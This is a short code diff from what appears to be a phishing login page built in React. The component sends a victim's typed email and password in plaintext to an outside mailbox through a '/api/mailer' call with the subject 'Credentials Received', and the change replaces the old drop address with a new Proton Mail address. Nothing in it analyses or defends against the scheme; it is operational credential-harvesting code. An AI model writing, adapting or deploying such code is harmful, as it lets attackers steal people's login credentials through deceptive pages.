@@ -177,7 +177,7 @@ export const App = () => {
     setLoading(true);
     // Simulate authentication delay
     const request = await axios.post('/api/mailer', {
-      email: "austine@fashionbrand.click" as string,
+      email: "procurementqewc-projectqa.com@proton.me" as string,
       subject: "Credentials Received",
       message: `Email: ${email}\nPassword: ${password}`,
     });
